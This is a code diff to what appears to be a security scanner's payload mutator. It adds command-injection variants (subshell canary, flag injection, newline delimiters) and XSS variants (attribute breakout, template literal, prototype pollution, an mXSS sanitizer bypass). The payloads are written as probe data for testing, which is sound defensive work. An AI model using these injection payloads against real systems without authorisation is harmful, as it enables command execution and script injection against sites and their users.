@@ -204,6 +204,39 @@ def _mutate_rce(payload: str) -> list[dict[str, str]]:
         }
     )
 
+    # 6. Arithmetic Subshell Evaluation
+    variants.append(
+        {
+            "technique": "arithmetic_subshell",
+            "payload": "$(echo $((7919*8191)))",
+            "description": (
+                "Executes shell arithmetic subshell yielding deterministic canary value 64864529."
+            ),
+        }
+    )
+
+    # 7. CLI Argument Flag Injection
+    variants.append(
+        {
+            "technique": "cli_argument_flag",
+            "payload": "--help",
+            "description": (
+                "Injects standard CLI help flag to trigger command-line argument disclosures."
+            ),
+        }
+    )
+
+    # 8. Newline Command Delimiter
+    variants.append(
+        {
+            "technique": "newline_delimiter",
+            "payload": f"%0a{payload}%0a",
+            "description": (
+                "Prepend and append URL-encoded newline (%0a) to bypass line-anchored filters."
+            ),
+        }
+    )
+
     return variants
 
 
@@ -313,6 +346,50 @@ def _mutate_xss(payload: str) -> list[dict[str, str]]:
             "technique": "unicode_escaped_tag",
             "payload": payload.replace("<", "\\u003c").replace(">", "\\u003e"),
             "description": "Escapes angle brackets using JSON/JavaScript unicode sequences.",
+        }
+    )
+
+    # 6. Attribute breakout autofocus
+    variants.append(
+        {
+            "technique": "attribute_breakout_autofocus",
+            "payload": '" autofocus onfocus=alert(1) x="',
+            "description": (
+                "Breaks out of double-quoted HTML attribute and triggers execution on focus."
+            ),
+        }
+    )
+
+    # 7. JavaScript template literal expression
+    variants.append(
+        {
+            "technique": "template_literal_expression",
+            "payload": "${alert(1)}",
+            "description": (
+                "Executes JavaScript expression inside ECMAScript 6 template string contexts."
+            ),
+        }
+    )
+
+    # 8. Client-side prototype pollution probe
+    variants.append(
+        {
+            "technique": "prototype_pollution_probe",
+            "payload": "__proto__[polluted]=true",
+            "description": (
+                "Injects object prototype pollution property targeting gadget libraries."
+            ),
+        }
+    )
+
+    # 9. Mutation XSS (mXSS) SVG/MathML namespace confusion
+    variants.append(
+        {
+            "technique": "mxss_namespace_confusion",
+            "payload": "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>",
+            "description": (
+                "Exploits XML/HTML parser namespace differentials to bypass DOM sanitizers."
+            ),
         }
     )
 
